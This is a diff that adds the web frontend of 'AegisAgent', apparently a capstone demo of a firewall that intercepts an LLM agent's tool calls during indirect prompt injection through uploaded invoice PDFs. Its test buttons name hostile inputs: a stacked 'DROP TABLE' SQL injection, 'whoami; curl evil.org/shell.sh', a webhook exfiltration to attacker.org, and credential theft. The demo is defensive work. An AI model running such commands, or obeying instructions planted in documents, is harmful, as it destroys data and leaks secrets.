@@ -1,0 +1,568 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AegisAgent v2.0 — Autonomous AI Runtime Firewall</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    body { background-color: #0b0f19; color: #e2e8f0; font-family: 'Inter', system-ui, sans-serif; }
+    .glass-card { background: rgba(17, 24, 39, 0.85); border: 1px solid rgba(55, 65, 81, 0.6); border-radius: 0.75rem; }
+    .mono { font-family: 'JetBrains Mono', 'Fira Code', monospace; }
+  </style>
+</head>
+<body class="min-h-screen p-4 md:p-6">
+
+  <!-- TOP HEADER BAR -->
+  <header class="glass-card p-4 mb-6 flex flex-col lg:flex-row items-start lg:items-center justify-between gap-4 border-l-4 border-emerald-500" id="topHeader">
+    <div>
+      <div class="flex items-center gap-3">
+        <span class="text-2xl">🛡️</span>
+        <h1 class="text-xl md:text-2xl font-bold tracking-tight text-white">AegisAgent v2.0 <span class="text-xs font-semibold px-2.5 py-1 rounded bg-emerald-500/20 text-emerald-400 border border-emerald-500/30 ml-2">Live Capstone Demo</span></h1>
+      </div>
+      <p class="text-xs md:text-sm text-slate-400 mt-1">Deterministic Data Taint-Tracking Proxy, Cryptographic HMAC CapTokens & AST Parameter Sanitizer</p>
+    </div>
+
+    <!-- BEFORE VS AFTER FIREWALL TOGGLE & STATUS BADGES -->
+    <div class="flex flex-wrap items-center gap-3">
+      <div class="flex items-center bg-slate-900 p-1.5 rounded-lg border border-slate-700">
+        <button id="btnProtectedMode" onclick="setFirewallMode(true)" class="px-3 py-1.5 rounded-md text-xs font-bold transition bg-emerald-600 text-white shadow">
+          🛡️ AFTER AEGIS (Protected)
+        </button>
+        <button id="btnVulnerableMode" onclick="setFirewallMode(false)" class="px-3 py-1.5 rounded-md text-xs font-bold transition text-slate-400 hover:text-white">
+          ⚠️ BEFORE AEGIS (Vulnerable)
+        </button>
+      </div>
+
+      <span id="firewallBadge" class="px-3 py-1.5 rounded-md text-xs font-bold mono bg-emerald-950 text-emerald-400 border border-emerald-600">
+        FIREWALL: ENFORCING (BLOCK)
+      </span>
+      <span id="stateBadge" class="px-3 py-1.5 rounded-md text-xs font-bold mono bg-blue-950 text-blue-400 border border-blue-600">
+        STATE: TRUSTED_USER
+      </span>
+      <button onclick="resetSystem()" class="px-3 py-1.5 rounded-md text-xs font-bold bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-600 transition">
+        🔄 Reset Session & Restore DB
+      </button>
+    </div>
+  </header>
+
+  <!-- LIVE ENTERPRISE SQLITE DATABASE INSPECTOR (SHOWS BEFORE/AFTER IMPACT) -->
+  <section class="glass-card p-4 mb-6 border border-slate-700/80">
+    <div class="flex flex-col md:flex-row md:items-center justify-between mb-3 gap-2">
+      <div>
+        <h2 class="text-sm font-bold uppercase tracking-wider text-indigo-400 flex items-center gap-2">
+          🗄️ FinCorp Enterprise SQLite Database — Live State Inspector
+        </h2>
+        <p class="text-xs text-slate-400">Watch what happens to these live corporate tables when an Indirect Prompt Injection executes <span class="text-rose-400 font-semibold">Without Aegis</span> vs. <span class="text-emerald-400 font-semibold">With Aegis</span>.</p>
+      </div>
+      <span id="dbIntegrityBadge" class="px-3 py-1 rounded text-xs font-bold mono bg-emerald-950 text-emerald-400 border border-emerald-600">
+        DB STATUS: 100% INTACT
+      </span>
+    </div>
+
+    <!-- Compromise Alert Banner (Hidden unless breached) -->
+    <div id="breachAlertBox" class="hidden mb-4 p-3 rounded-lg bg-rose-950/90 border border-rose-500 text-rose-200 text-xs mono">
+      <div class="font-bold text-rose-400 text-sm mb-1">🚨 CRITICAL BREACH DETECTED (UNPROTECTED LLM EXECUTION):</div>
+      <ul id="breachEventsList" class="list-disc list-inside space-y-1"></ul>
+    </div>
+
+    <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+      <!-- Table 1: Vendors Table -->
+      <div class="bg-slate-900/90 p-3 rounded-lg border border-slate-800">
+        <div class="flex justify-between items-center mb-2">
+          <span class="text-xs font-bold mono text-slate-300">TABLE: <code class="text-amber-400">vendors</code> (Target of <code class="text-rose-400">DROP TABLE</code> attack)</span>
+          <span id="vendorTableStatus" class="text-[11px] mono text-emerald-400">● Online (3 rows)</span>
+        </div>
+        <div id="vendorsTableContainer" class="overflow-x-auto"></div>
+      </div>
+
+      <!-- Table 2: Secret API Credentials Table -->
+      <div class="bg-slate-900/90 p-3 rounded-lg border border-slate-800">
+        <div class="flex justify-between items-center mb-2">
+          <span class="text-xs font-bold mono text-slate-300">TABLE: <code class="text-rose-400">api_credentials</code> (Restricted Vault — Target of Exfiltration)</span>
+          <span class="text-[11px] mono text-amber-400">🔒 Taint-Restricted</span>
+        </div>
+        <div id="credsTableContainer" class="overflow-x-auto"></div>
+      </div>
+    </div>
+  </section>
+
+  <!-- MAIN 2-COLUMN WORKSPACE -->
+  <div class="grid grid-cols-1 lg:grid-cols-3 gap-6 mb-6">
+    
+    <!-- LEFT 2 COLUMNS: AUTONOMOUS AGENT CONSOLE -->
+    <div class="lg:col-span-2 glass-card p-5 flex flex-col justify-between">
+      <div>
+        <div class="flex items-center justify-between border-b border-slate-800 pb-3 mb-4">
+          <div>
+            <h2 class="text-base font-bold text-white">🤖 Agent Console (Deterministic Replay Harness)</h2>
+            <p class="text-xs text-slate-400">Upload any <code class="text-emerald-400">.pdf</code> or <code class="text-emerald-400">.txt</code> invoice to test live Indirect Prompt Injection.</p>
+          </div>
+          <span class="text-xs mono px-2 py-1 rounded bg-slate-800 text-slate-300">pypdf + sqlparse + bashlex</span>
+        </div>
+
+        <!-- Optional API Key Input for Live External LLM Synthesis -->
+        <div class="mb-3">
+          <label class="block text-xs font-bold uppercase tracking-wider text-slate-300 mb-1">
+            🔑 Optional: External LLM API Key (Gemini AI Studio / Groq / OpenAI)
+          </label>
+          <input 
+            type="password" 
+            id="apiKeyInput" 
+            placeholder="Paste AI Studio key (AIza...), Groq (gsk_...), or OpenAI (sk-...) — leave empty for the local deterministic engine" 
+            class="w-full bg-slate-950 border border-slate-700 rounded-lg p-2 text-xs mono text-slate-200 focus:outline-none focus:border-indigo-500" 
+          />
+        </div>
+
+        <!-- Step 1: Upload File -->
+        <div class="mb-4 bg-slate-900/70 p-3.5 rounded-lg border border-slate-800">
+          <label class="block text-xs font-bold uppercase tracking-wider text-slate-300 mb-2">
+            📁 Step 1: Upload Invoice Document Live (.pdf or .txt)
+          </label>
+          <div class="flex flex-col sm:flex-row gap-2">
+            <input type="file" id="invoiceFileInput" accept=".pdf,.txt" class="block w-full text-xs text-slate-300 file:mr-3 file:py-1.5 file:px-3 file:rounded file:border-0 file:text-xs file:font-semibold file:bg-indigo-600 file:text-white hover:file:bg-indigo-500 cursor-pointer bg-slate-950 rounded border border-slate-700 p-1" />
+            <button onclick="uploadInvoiceFile()" class="px-4 py-1.5 bg-indigo-600 hover:bg-indigo-500 text-white font-bold text-xs rounded transition shrink-0">
+              Upload & Lock Target
+            </button>
+          </div>
+          <p id="uploadStatusMsg" class="text-xs text-emerald-400 mono mt-2 hidden"></p>
+        </div>
+
+        <!-- Step 2: Prompt Input -->
+        <div class="mb-4">
+          <label class="block text-xs font-bold uppercase tracking-wider text-slate-300 mb-1.5">
+            🎯 Step 2: Active Agent Task Prompt
+          </label>
+          <textarea id="agentPrompt" rows="2" class="w-full bg-slate-950 border border-slate-700 rounded-lg p-2.5 text-xs mono text-slate-200 focus:outline-none focus:border-indigo-500">Please ingest 'stealth.pdf' using ingest_pdf_document and verify the vendor status in the vendors SQL table.</textarea>
+          <div class="flex flex-wrap gap-2 mt-2">
+            <button onclick="setQuickPrompt('real_clean.pdf')" class="text-[11px] bg-slate-800 hover:bg-slate-700 text-emerald-400 px-2.5 py-1 rounded border border-slate-700 mono">
+              Clean Sample (real_clean.pdf)
+            </button>
+            <button onclick="setQuickPrompt('stealth.pdf')" class="text-[11px] bg-slate-800 hover:bg-slate-700 text-rose-400 px-2.5 py-1 rounded border border-slate-700 mono">
+              Multi-Attack (stealth.pdf)
+            </button>
+            <button onclick="setQuickPrompt('real_malicious.pdf')" class="text-[11px] bg-slate-800 hover:bg-slate-700 text-amber-400 px-2.5 py-1 rounded border border-slate-700 mono">
+              Obfuscated (real_malicious.pdf)
+            </button>
+            <button onclick="runAutonomousAgent()" id="runAgentBtn" class="ml-auto px-5 py-1.5 bg-emerald-600 hover:bg-emerald-500 text-white font-bold text-xs rounded-md shadow-lg transition">
+              ▶ Run Autonomous Agent
+            </button>
+          </div>
+        </div>
+
+        <!-- Step 3: Live Execution Trace -->
+        <div class="mb-4">
+          <h3 class="text-xs font-bold uppercase tracking-wider text-slate-400 mb-2">Autonomous Agent Tool-Calling Trace:</h3>
+          <div id="agentTraceContainer" class="space-y-2 max-h-64 overflow-y-auto pr-1">
+            <div class="text-xs text-slate-500 italic p-3 bg-slate-900/40 rounded border border-slate-800">
+              Click "Run Autonomous Agent" to inspect real-time tool calls...
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 4: Final Agent Response -->
+        <div>
+          <h3 class="text-xs font-bold uppercase tracking-wider text-slate-400 mb-2">Final Agent Output / Graceful Recovery (FR-5):</h3>
+          <pre id="agentFinalOutput" class="bg-slate-950 border border-slate-800 rounded-lg p-3.5 text-xs mono text-slate-200 whitespace-pre-wrap max-h-60 overflow-y-auto">Awaiting execution...</pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- RIGHT COLUMN: MANUAL UNIT TESTER -->
+    <div class="glass-card p-5 flex flex-col justify-between">
+      <div>
+        <h2 class="text-base font-bold text-white border-b border-slate-800 pb-3 mb-3">🧪 Manual Tool-Call Unit Tester</h2>
+        <p class="text-xs text-slate-400 mb-4">Test individual tool calls directly against the firewall decorator:</p>
+
+        <div class="space-y-2 text-xs">
+          <div class="text-[11px] font-bold uppercase text-emerald-400 tracking-wider mb-1">Phase 1: Trusted State Actions</div>
+          <button onclick="runManualTest(1)" class="w-full text-left p-2.5 rounded bg-slate-900 hover:bg-slate-800 border border-slate-700 transition mono">
+            1. Safe SQL: SELECT FROM vendors
+          </button>
+          <button onclick="runManualTest(2)" class="w-full text-left p-2.5 rounded bg-slate-900 hover:bg-slate-800 border border-slate-700 transition mono">
+            2. Safe OS Shell: run_system_Diagnostics("whoami")
+          </button>
+
+          <div class="text-[11px] font-bold uppercase text-amber-400 tracking-wider mt-4 mb-1">Phase 2: Trigger Taint Source</div>
+          <button onclick="runManualTest(3)" class="w-full text-left p-2.5 rounded bg-amber-950/40 hover:bg-amber-900/50 border border-amber-700/60 text-amber-300 transition mono">
+            3. Ingest Untrusted Invoice (Flips to TAINTED)
+          </button>
+
+          <div class="text-[11px] font-bold uppercase text-rose-400 tracking-wider mt-4 mb-1">Phase 3: Malicious Exploits</div>
+          <button onclick="runManualTest(4)" class="w-full text-left p-2.5 rounded bg-rose-950/30 hover:bg-rose-900/40 border border-rose-800/60 text-rose-300 transition mono">
+            4. Steal Keys: SELECT secret_key FROM api_credentials
+          </button>
+          <button onclick="runManualTest(5)" class="w-full text-left p-2.5 rounded bg-rose-950/30 hover:bg-rose-900/40 border border-rose-800/60 text-rose-300 transition mono">
+            5. Stacked SQLi: SELECT *; DROP TABLE vendors;
+          </button>
+          <button onclick="runManualTest(6)" class="w-full text-left p-2.5 rounded bg-rose-950/30 hover:bg-rose-900/40 border border-rose-800/60 text-rose-300 transition mono">
+            6. RCE Attack: whoami; curl evil.org/shell.sh
+          </button>
+          <button onclick="runManualTest(7)" class="w-full text-left p-2.5 rounded bg-rose-950/30 hover:bg-rose-900/40 border border-rose-800/60 text-rose-300 transition mono">
+            7. Exfil Webhook: dispatch_webhook(attacker.org)
+          </button>
+
+          <div class="text-[11px] font-bold uppercase text-indigo-400 tracking-wider mt-4 mb-1">Phase 4: Parser-Level Bypass Checks</div>
+          <button onclick="runManualTest(8)" class="w-full text-left p-2.5 rounded bg-indigo-950/30 hover:bg-indigo-900/40 border border-indigo-800/60 text-indigo-300 transition mono">
+            8. Unbalanced DDL: DROP TABLE vendors (no semicolon)
+          </button>
+          <button onclick="runManualTest(9)" class="w-full text-left p-2.5 rounded bg-indigo-950/30 hover:bg-indigo-900/40 border border-indigo-800/60 text-indigo-300 transition mono">
+            9. Arbitrary file write: ATTACH DATABASE
+          </button>
+          <button onclick="runManualTest(10)" class="w-full text-left p-2.5 rounded bg-indigo-950/30 hover:bg-indigo-900/40 border border-indigo-800/60 text-indigo-300 transition mono">
+            10. Schema disclosure: sqlite_master dump
+          </button>
+        </div>
+      </div>
+
+      <div class="mt-4 pt-3 border-t border-slate-800">
+        <span class="text-xs font-bold uppercase text-slate-400 block mb-1.5">Latest Manual Tool Return Value:</span>
+        <pre id="manualTestOutput" class="bg-slate-950 border border-slate-800 rounded p-2.5 text-xs mono text-slate-300 whitespace-pre-wrap min-h-[60px]">Ready.</pre>
+      </div>
+    </div>
+  </div>
+
+  <!-- METRICS CARDS & PROVENANCE DAG -->
+  <div class="grid grid-cols-1 md:grid-cols-4 gap-4 mb-6">
+    <div class="glass-card p-4">
+      <div class="text-xs text-slate-400 uppercase font-bold">Active Session & CapToken</div>
+      <div id="metricSessionId" class="text-lg font-bold text-white mono mt-1">sess-...</div>
+      <div id="metricCapToken" class="text-[11px] text-emerald-400 mono break-all mt-1">CapToken: ...</div>
+    </div>
+    <div class="glass-card p-4">
+      <div class="text-xs text-slate-400 uppercase font-bold">Intercepted Tool Calls</div>
+      <div id="metricTotalCalls" class="text-2xl font-bold text-white mono mt-1">0</div>
+      <div class="text-xs text-slate-400 mt-1">100% Inline Proxy Coverage</div>
+    </div>
+    <div class="glass-card p-4">
+      <div class="text-xs text-slate-400 uppercase font-bold">Exploits Blocked</div>
+      <div id="metricBlockedCalls" class="text-2xl font-bold text-rose-400 mono mt-1">0</div>
+      <div class="text-xs text-slate-400 mt-1">AST & Taint Policy Enforcement</div>
+    </div>
+    <div class="glass-card p-4">
+      <div class="text-xs text-slate-400 uppercase font-bold">Mean Inspection Latency</div>
+      <div id="metricLatency" class="text-2xl font-bold text-indigo-400 mono mt-1">0.000 ms</div>
+      <div class="text-xs text-slate-400 mt-1">Target NFR-1: &lt; 15.00 ms</div>
+    </div>
+  </div>
+
+  <!-- PROVENANCE DAG & OPENTELEMETRY LOG TABLE -->
+  <div class="grid grid-cols-1 lg:grid-cols-3 gap-6">
+    <div class="glass-card p-4">
+      <h3 class="text-sm font-bold text-white mb-1">🔗 Data Provenance DAG</h3>
+      <p class="text-xs text-slate-400 mb-3">Tracks untrusted external data sources ingested into context.</p>
+      <div id="dagContainer" class="space-y-2 text-xs mono"></div>
+    </div>
+
+    <div class="lg:col-span-2 glass-card p-4 overflow-x-auto">
+      <h3 class="text-sm font-bold text-white mb-3">📊 Real-Time OpenTelemetry Interception Log</h3>
+      <table class="w-full text-left border-collapse text-xs mono">
+        <thead>
+          <tr class="border-b border-slate-800 text-slate-400">
+            <th class="py-2 px-2">Trace ID</th>
+            <th class="py-2 px-2">Tool Name</th>
+            <th class="py-2 px-2">Arguments</th>
+            <th class="py-2 px-2">State</th>
+            <th class="py-2 px-2">Verdict</th>
+            <th class="py-2 px-2">Latency</th>
+            <th class="py-2 px-2">AST / Policy Notes</th>
+          </tr>
+        </thead>
+        <tbody id="telemetryTableBody" class="divide-y divide-slate-800/60"></tbody>
+      </table>
+    </div>
+  </div>
+
+  <script>
+    /* Demo-control endpoints require this token. It must match AEGIS_DEMO_TOKEN
+       on the server (server.py). Change both if you deploy this anywhere. */
+    const AEGIS_DEMO_TOKEN = 'fincorp-demo-2026';
+    const _aegisFetch = window.fetch.bind(window);
+    window.fetch = (url, opts = {}) => {
+      const method = (opts.method || 'GET').toUpperCase();
+      if (method !== 'GET') {
+        opts.headers = Object.assign({ 'X-Demo-Token': AEGIS_DEMO_TOKEN }, opts.headers || {});
+      }
+      return _aegisFetch(url, opts);
+    };
+
+    function setQuickPrompt(filename) {
+      document.getElementById('agentPrompt').value = `Please ingest '${filename}' using ingest_pdf_document and verify the vendor status in the vendors SQL table.`;
+    }
+
+    async function setFirewallMode(enabled) {
+      await fetch('/api/firewall/toggle', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ enabled })
+      });
+      document.getElementById('agentTraceContainer').innerHTML = `<div class="text-xs text-slate-400 p-3 bg-slate-900/40 rounded border border-slate-800">Mode switched to <b>${enabled ? 'PROTECTED (AFTER AEGIS)' : 'VULNERABLE (BEFORE AEGIS)'}</b>. Database restored. Click "Run Autonomous Agent" to test!</div>`;
+      document.getElementById('agentFinalOutput').textContent = 'Ready to run demonstration...';
+      await refreshTelemetry();
+    }
+
+    async function resetSystem() {
+      const res = await fetch('/api/reset', { method: 'POST' });
+      const data = await res.json();
+      document.getElementById('manualTestOutput').textContent = data.message;
+      document.getElementById('agentTraceContainer').innerHTML = '<div class="text-xs text-slate-500 italic p-3 bg-slate-900/40 rounded border border-slate-800">Session & Database reset to clean state.</div>';
+      document.getElementById('agentFinalOutput').textContent = 'Awaiting execution...';
+      await refreshTelemetry();
+    }
+
+    async function uploadInvoiceFile() {
+      const input = document.getElementById('invoiceFileInput');
+      if (!input.files || input.files.length === 0) {
+        alert('Please select a .pdf or .txt file first.');
+        return;
+      }
+      const formData = new FormData();
+      formData.append('file', input.files[0]);
+
+      const res = await fetch('/api/upload', { method: 'POST', body: formData });
+      const data = await res.json();
+      if (data.status === 'uploaded') {
+        const msgEl = document.getElementById('uploadStatusMsg');
+        msgEl.textContent = `✅ Uploaded & Locked to '${data.filename}' (Session & DB Reset)`;
+        msgEl.classList.remove('hidden');
+        setQuickPrompt(data.filename);
+        await refreshTelemetry();
+      }
+    }
+
+    async function runAutonomousAgent() {
+      const prompt = document.getElementById('agentPrompt').value;
+      const apiKeyInput = document.getElementById('apiKeyInput');
+      const apiKey = apiKeyInput ? apiKeyInput.value.trim() : null;
+
+      const btn = document.getElementById('runAgentBtn');
+      btn.disabled = true;
+      btn.textContent = '⏳ Running...';
+
+      try {
+        const res = await fetch('/api/agent/run', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ 
+            prompt: prompt,
+            api_key: apiKey ? apiKey : null
+          })
+        });
+        const data = await res.json();
+
+        const traceContainer = document.getElementById('agentTraceContainer');
+        traceContainer.innerHTML = '';
+
+        data.trace.forEach(item => {
+          const isBlocked = item.status.includes('BLOCKED');
+          const isCompromised = item.status.includes('COMPROMISED') || item.status.includes('FAILED');
+          let badgeClass = 'bg-emerald-950 text-emerald-400 border-emerald-700';
+          if (isBlocked) badgeClass = 'bg-rose-950 text-rose-400 border-rose-600';
+          if (isCompromised) badgeClass = 'bg-amber-950 text-amber-300 border-amber-500';
+
+          traceContainer.innerHTML += `
+            <div class="p-2.5 rounded bg-slate-900/90 border border-slate-800 text-xs mono">
+              <div class="flex items-center justify-between mb-1">
+                <span class="font-bold text-slate-200">Turn ${item.turn}: agent called <span class="text-indigo-400">${item.tool}</span>(${JSON.stringify(item.args)})</span>
+                <span class="px-2 py-0.5 text-[10px] font-bold rounded border ${badgeClass}">${item.status}</span>
+              </div>
+              <div class="text-slate-400 break-words">Return -&gt; ${item.output}</div>
+            </div>
+          `;
+        });
+
+        document.getElementById('agentFinalOutput').textContent = data.final_response;
+      } catch (err) {
+        document.getElementById('agentFinalOutput').textContent = `Execution Error: ${err.message}`;
+      } finally {
+        btn.disabled = false;
+        btn.textContent = '▶ Run Autonomous Agent';
+        await refreshTelemetry();
+      }
+    }
+
+    async function runManualTest(actionId) {
+      const res = await fetch('/api/manual/test', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ action_id: actionId })
+      });
+      const data = await res.json();
+      document.getElementById('manualTestOutput').textContent = data.result;
+      await refreshTelemetry();
+    }
+
+    function renderDatabaseTables(dbState) {
+      const vendorsContainer = document.getElementById('vendorsTableContainer');
+      const vendorStatus = document.getElementById('vendorTableStatus');
+      const dbBadge = document.getElementById('dbIntegrityBadge');
+      const breachBox = document.getElementById('breachAlertBox');
+      const breachList = document.getElementById('breachEventsList');
+
+      // Show/Hide Compromise Alert Banner
+      if (dbState.compromise_events && dbState.compromise_events.length > 0) {
+        breachBox.classList.remove('hidden');
+        breachList.innerHTML = dbState.compromise_events.map(e => `<li>${e}</li>`).join('');
+      } else {
+        breachBox.classList.add('hidden');
+      }
+
+      if (!dbState.vendors_table_intact) {
+        vendorStatus.textContent = '❌ WIPED BY SQL INJECTION (DROP TABLE)';
+        vendorStatus.className = 'text-[11px] mono text-rose-400 font-bold';
+        dbBadge.textContent = 'DB STATUS: COMPROMISED / TABLE DROPPED!';
+        dbBadge.className = 'px-3 py-1 rounded text-xs font-bold mono bg-rose-950 text-rose-400 border border-rose-500 animate-pulse';
+        vendorsContainer.innerHTML = `
+          <div class="p-4 rounded bg-rose-950/60 border border-rose-600 text-rose-200 text-xs mono text-center">
+            💥 <b>CRITICAL: Table 'vendors' does not exist!</b><br/>
+            Destroyed by untrusted LLM executing stacked query: <code>DROP TABLE vendors;</code>
+          </div>
+        `;
+      } else {
+        vendorStatus.textContent = `● Online (${dbState.vendors.length} rows)`;
+        vendorStatus.className = 'text-[11px] mono text-emerald-400';
+        if (dbState.compromise_events && dbState.compromise_events.length > 0) {
+          dbBadge.textContent = 'DB STATUS: CREDENTIALS EXFILTRATED!';
+          dbBadge.className = 'px-3 py-1 rounded text-xs font-bold mono bg-amber-950 text-amber-400 border border-amber-500';
+        } else {
+          dbBadge.textContent = 'DB STATUS: 100% INTACT';
+          dbBadge.className = 'px-3 py-1 rounded text-xs font-bold mono bg-emerald-950 text-emerald-400 border border-emerald-600';
+        }
+
+        vendorsContainer.innerHTML = `
+          <table class="w-full text-left text-xs mono">
+            <thead>
+              <tr class="border-b border-slate-800 text-slate-400">
+                <th class="py-1 px-2">ID</th>
+                <th class="py-1 px-2">Company Name</th>
+                <th class="py-1 px-2">Status</th>
+                <th class="py-1 px-2">Amount</th>
+              </tr>
+            </thead>
+            <tbody class="divide-y divide-slate-800/50">
+              ${dbState.vendors.map(v => `
+                <tr>
+                  <td class="py-1 px-2 text-slate-400">${v.id}</td>
+                  <td class="py-1 px-2 text-white">${v.company_name}</td>
+                  <td class="py-1 px-2 text-emerald-400">${v.invoice_status}</td>
+                  <td class="py-1 px-2 text-slate-300">$${v.amount_usd}</td>
+                </tr>
+              `).join('')}
+            </tbody>
+          </table>
+        `;
+      }
+
+      // Render Credentials Table
+      const credsContainer = document.getElementById('credsTableContainer');
+      credsContainer.innerHTML = `
+        <table class="w-full text-left text-xs mono">
+          <thead>
+            <tr class="border-b border-slate-800 text-slate-400">
+              <th class="py-1 px-2">Service Name</th>
+              <th class="py-1 px-2">Secret Key</th>
+            </tr>
+          </thead>
+          <tbody class="divide-y divide-slate-800/50">
+            ${dbState.api_credentials.map(c => `
+              <tr>
+                <td class="py-1 px-2 text-amber-300">${c.service_name}</td>
+                <td class="py-1 px-2 text-rose-400">${c.secret_key}</td>
+              </tr>
+            `).join('')}
+          </tbody>
+        </table>
+      `;
+    }
+
+    async function refreshTelemetry() {
+      const res = await fetch('/api/telemetry');
+      const data = await res.json();
+
+      // Update Mode Buttons & Header Styling
+      const btnProtected = document.getElementById('btnProtectedMode');
+      const btnVulnerable = document.getElementById('btnVulnerableMode');
+      const fwBadge = document.getElementById('firewallBadge');
+      const topHeader = document.getElementById('topHeader');
+
+      if (data.firewall_enabled) {
+        btnProtected.className = 'px-3 py-1.5 rounded-md text-xs font-bold transition bg-emerald-600 text-white shadow';
+        btnVulnerable.className = 'px-3 py-1.5 rounded-md text-xs font-bold transition text-slate-400 hover:text-white';
+        fwBadge.textContent = 'FIREWALL: ENFORCING (BLOCK)';
+        fwBadge.className = 'px-3 py-1.5 rounded-md text-xs font-bold mono bg-emerald-950 text-emerald-400 border border-emerald-600';
+        topHeader.className = 'glass-card p-4 mb-6 flex flex-col lg:flex-row items-start lg:items-center justify-between gap-4 border-l-4 border-emerald-500';
+      } else {
+        btnVulnerable.className = 'px-3 py-1.5 rounded-md text-xs font-bold transition bg-rose-600 text-white shadow';
+        btnProtected.className = 'px-3 py-1.5 rounded-md text-xs font-bold transition text-slate-400 hover:text-white';
+        fwBadge.textContent = 'FIREWALL: DISABLED (VULNERABLE)';
+        fwBadge.className = 'px-3 py-1.5 rounded-md text-xs font-bold mono bg-rose-950 text-rose-400 border border-rose-500 animate-pulse';
+        topHeader.className = 'glass-card p-4 mb-6 flex flex-col lg:flex-row items-start lg:items-center justify-between gap-4 border-l-4 border-rose-500';
+      }
+
+      // State Badge
+      const stateBadge = document.getElementById('stateBadge');
+      stateBadge.textContent = `STATE: ${data.session_state}`;
+      if (data.session_state === 'TAINTED_EXTERNAL') {
+        stateBadge.className = 'px-3 py-1.5 rounded-md text-xs font-bold mono bg-amber-950 text-amber-400 border border-amber-600';
+      } else if (data.session_state === 'UNPROTECTED_BYPASS') {
+        stateBadge.className = 'px-3 py-1.5 rounded-md text-xs font-bold mono bg-rose-950 text-rose-400 border border-rose-600';
+      } else {
+        stateBadge.className = 'px-3 py-1.5 rounded-md text-xs font-bold mono bg-blue-950 text-blue-400 border border-blue-600';
+      }
+
+      // Metrics
+      document.getElementById('metricSessionId').textContent = data.session_id;
+      document.getElementById('metricCapToken').textContent = `CapToken: ${data.cap_token}`;
+      document.getElementById('metricTotalCalls').textContent = data.total_calls;
+      document.getElementById('metricBlockedCalls').textContent = data.blocked_calls;
+      document.getElementById('metricLatency').textContent = `${data.mean_latency_ms} ms`;
+
+      // Render Live SQLite Database Tables
+      if (data.db_state) {
+        renderDatabaseTables(data.db_state);
+      }
+
+      // Render DAG
+      const dagContainer = document.getElementById('dagContainer');
+      if (data.provenance_dag.length === 0) {
+        dagContainer.innerHTML = '<div class="text-slate-500 italic">No external taint sources ingested yet.</div>';
+      } else {
+        dagContainer.innerHTML = data.provenance_dag.map(n => `
+          <div class="p-2.5 rounded bg-amber-950/30 border border-amber-700/50 text-amber-200">
+            <div class="font-bold text-amber-400">Node [${n.node_id}] — TAINT SOURCE</div>
+            <div>Tool: ${n.tool}</div>
+            <div>URI: ${n.source_uri}</div>
+            <div>SHA-256: ${n.sha256_hash}</div>
+          </div>
+        `).join('');
+      }
+
+      // Render Telemetry Table
+      const tbody = document.getElementById('telemetryTableBody');
+      if (data.telemetry_log.length === 0) {
+        tbody.innerHTML = '<tr><td colspan="7" class="py-4 text-center text-slate-500 italic">No tool calls recorded in current session.</td></tr>';
+      } else {
+        tbody.innerHTML = data.telemetry_log.map(row => {
+          let vBadge = 'bg-emerald-950 text-emerald-400 border-emerald-700';
+          if (row.verdict === 'BLOCK') vBadge = 'bg-rose-950 text-rose-400 border-rose-600';
+          if (row.verdict === 'BYPASSED') vBadge = 'bg-amber-950 text-amber-300 border-amber-500';
+          return `
+            <tr class="hover:bg-slate-900/50">
+              <td class="py-2 px-2 text-slate-400">${row.trace_id}</td>
+              <td class="py-2 px-2 font-bold text-indigo-400">${row.tool_name}</td>
+              <td class="py-2 px-2 text-slate-300 max-w-xs truncate">${JSON.stringify(row.arguments)}</td>
+              <td class="py-2 px-2 text-slate-300">${row.session_state}</td>
+              <td class="py-2 px-2"><span class="px-2 py-0.5 rounded text-[10px] font-bold border ${vBadge}">${row.verdict}</span></td>
+              <td class="py-2 px-2 text-slate-400">${row.latency_ms} ms</td>
+              <td class="py-2 px-2 text-slate-300">${row.reason}</td>
+            </tr>
+          `;
+        }).join('');
+      }
+    }
+
+    // Initial load
+    refreshTelemetry();
+  </script>
+</body>
+</html>
